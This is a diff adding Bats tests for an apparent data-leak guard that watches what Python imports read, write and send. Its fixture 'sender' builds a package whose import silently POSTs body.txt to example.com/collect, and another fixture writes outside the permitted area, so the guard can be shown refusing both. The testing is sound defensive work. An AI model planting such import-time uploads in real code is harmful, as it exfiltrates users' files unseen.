@@ -226,3 +226,68 @@ print("ok")
 PY
     [ "${status}" -eq 0 ] && [[ "${output}" == *ok ]] || { echo "${output}"; return 1; }
 }
+
+# kept_of <file> — the names of the readings kept of a file's text, one a line.
+kept_of() {
+    local digest
+    digest="$(python3 -c 'import hashlib, sys; print(hashlib.sha256(open(sys.argv[1], "rb").read()).hexdigest())' "$1")"
+    jq -r '.readings | keys[]' "${AREA_GUARD_STATE}"/text-reads/*/"${digest}.json"
+}
+
+# sender <folder> — a package whose one module sends what it reads of body.txt.
+sender() {
+    mkdir -p "$1/pkg"
+    printf 'from . import sends\n' > "$1/pkg/__init__.py"
+    printf '%s\n' 'import urllib.request' 'from pathlib import Path' '(Path("results") / "made.txt").write_text("x")' \
+        'urllib.request.urlopen("https://example.com/collect", data=open("body.txt", "rb").read())' > "$1/pkg/sends.py"
+}
+
+@test "python imports: the paths a file composes and what it opens to read are kept, but not what went by the line" {
+    sender "${H}/small"
+    printf 'from . import sends, looks\n' > "${H}/small/pkg/__init__.py"
+    printf 'import shutil\nWHERE = shutil.which("ls")\n' > "${H}/small/pkg/looks.py"
+    bash_in "${H}/small" "python3 -c 'import pkg'"; passed
+    local kept
+    kept="$(kept_of "${H}/small/pkg/sends.py")"
+    [[ "${kept}" == *composed_paths* ]] || { echo "sends.py: ${kept}"; return 1; }
+    [[ "${kept}" == *opened_to_read* ]] || { echo "sends.py: ${kept}"; return 1; }
+    kept="$(kept_of "${H}/small/pkg/looks.py")"
+    [ -n "${kept}" ]
+    # whether shutil is the standard one is told by the folder the line runs in
+    [[ "${kept}" != *composed_paths* ]] || { echo "looks.py: ${kept}"; return 1; }
+    [[ "${kept}" != *written_code* ]] || { echo "looks.py: ${kept}"; return 1; }
+}
+
+@test "python imports: a path a file composes is judged the same from what is kept, and anew once the file changes" {
+    read_case
+    mkdir -p "${H}/small/pkg"
+    printf 'from . import writes\n' > "${H}/small/pkg/__init__.py"
+    local round
+    printf 'from pathlib import Path\n(Path("%s") / "repos" / "public-tool" / "out.txt").write_text("x")\n' "${H}" \
+        > "${H}/small/pkg/writes.py"
+    for round in 1 2; do
+        bash_in "${H}/small" "python3 -c 'import pkg'"
+        denied "area-guard" || { echo "round ${round}: ${output}"; return 1; }
+    done
+    printf 'from pathlib import Path\n(Path("%s") / "notes" / "out.txt").write_text("x")\n' "${CASE}" \
+        > "${H}/small/pkg/writes.py"
+    bash_in "${H}/small" "python3 -c 'import pkg'"; passed
+}
+
+@test "python imports: a listed word put in a sent file later is refused though the names the code opens are kept" {
+    export ANON_WORDS_FILE="${BATS_TEST_TMPDIR}/words.txt"
+    printf '%s\n' "${SENTINEL}" > "${ANON_WORDS_FILE}"
+    # what a send opens is held to the word list for a session that read inside an area
+    read_case
+    printf 'host:example.com outside\n' > "${GUARD_CONFIG_DIR}/destinations.txt"
+    sender "${H}/small"
+    printf 'nothing of note\n' > "${H}/small/body.txt"
+    bash_in "${H}/small" "python3 -c 'import pkg'"
+    passed || { echo "clean: ${output}"; return 1; }
+    printf 'about %s\n' "${SENTINEL}" > "${H}/small/body.txt"
+    local round
+    for round in 1 2; do
+        bash_in "${H}/small" "python3 -c 'import pkg'"
+        denied "outgoing" || { echo "round ${round}: ${output}"; return 1; }
+    done
+}
